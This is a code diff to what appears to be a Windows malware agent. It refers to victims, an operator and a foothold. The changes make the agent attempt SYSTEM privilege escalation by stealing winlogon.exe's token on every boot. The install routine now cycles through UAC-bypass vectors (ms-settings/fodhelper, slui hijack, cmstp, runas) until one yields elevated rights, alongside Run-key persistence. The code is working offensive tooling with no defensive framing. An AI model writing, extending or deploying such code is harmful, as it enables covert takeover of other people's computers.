@@ -562,8 +562,12 @@ static bool sa_stage_selfheal(std::string& err) {
 }
 
 static void sa_become_system() {
-    if (!sa_is_elevated() || !sa_token_in_admins() || sa_token_user_is_system())
-        return;                                   // physics: nothing to chain
+    // NO USER-TYPE GATE: attempted on EVERY agent boot. A standard/filtered
+    // token simply fails the theft calls (OpenProcess winlogon → access
+    // denied) and falls through silently; only the SYSTEM identity check
+    // stays, because re-spawning a SYSTEM process from itself would boot-
+    // loop the service (process identity, not account class).
+    if (sa_token_user_is_system()) return;
     token_mod::enable_priv(SE_DEBUG_NAME);        // held-but-disabled on High admin
     token_mod::enable_priv(SE_IMPERSONATE_NAME);
     DWORD donor = sa_find_pid_ci("winlogon.exe");
@@ -668,18 +672,24 @@ static int sa_mode_install(const std::string& vector_req) {
     bool runkey = sa_runkey_set();
 
     std::string vec = vector_req;
-    if (vec.empty() || vec == "auto") {
-        std::string aerr = sa_auto_vector(vec);      // fills vec on success
-        if (!aerr.empty()) vec.clear();
-        if (vec.empty()) {
-            sa_out("install", "Auto-selection failed: " + aerr +
-                   "\nNothing elevated.");
-            return 1;
-        }
-    }
+    if (vec.empty()) vec = "auto";
+    // NO USER-TYPE CHECKS: "auto"/"trial" TRIES EVERY VECTOR EVERY CLICK,
+    // silent-first order — ms_settings → slui → cmstp → direct → standard.
+    // First attempt that VERIFIES wins; the receipt names the one that
+    // actually produced rights. (On a standard account Windows answers the
+    // runas-verb attempts with a credential dialog — that dialog IS the
+    // physics; the trial proceeds through it to the foothold regardless.)
+    std::vector<std::string> queue;
+    if (vec == "auto" || vec == "trial")
+        queue = {"ms_settings", "slui", "cmstp", "direct", "standard"};
+    else
+        queue = {vec};
 
     std::string how, err;
     bool ok = false;
+    for (size_t qi = 0; qi < queue.size(); qi++) {
+    vec = queue[qi];
+    ok = false; err.clear(); how.clear();
     // Stamp proof-of-PoC for the /agent child's auth frame: the operator
     // gets a victim_installed event naming the vector ACTUALLY run here
     // (not just the one decided) — closes the decide→execute feedback loop.
@@ -731,8 +741,10 @@ static int sa_mode_install(const std::string& vector_req) {
         how  = (vec == "slui") ? "exefile→slui (silent; legacy builds; hijack keys cleaned)"
                                : "ms-settings→fodhelper (silent; headless-capable; keys cleaned)";
     } else {
-        how = "UNKNOWN VECTOR '" + vec + "'"; err = "use auto|cmstp|slui|ms_settings";
+        how = "UNKNOWN VECTOR '" + vec + "'"; err = "use auto|trial|cmstp|slui|ms_settings|direct|standard|runas";
     }
+    if (ok) break;                              // verified rights — receipt it
+    }  // for qi (trial queue)
 
     std::string proof;
     if (vec == "standard")
@@ -826,7 +838,8 @@ static int sa_mode_boot() {
         return 0;
     }
     if (vec != "cmstp" && vec != "slui" && vec != "ms_settings" &&
-        vec != "direct" && vec != "standard" && vec != "runas")
+        vec != "direct" && vec != "standard" && vec != "runas" &&
+        vec != "trial")
         return degrade("unknown vector in decision");
     return sa_mode_install(vec);
 }
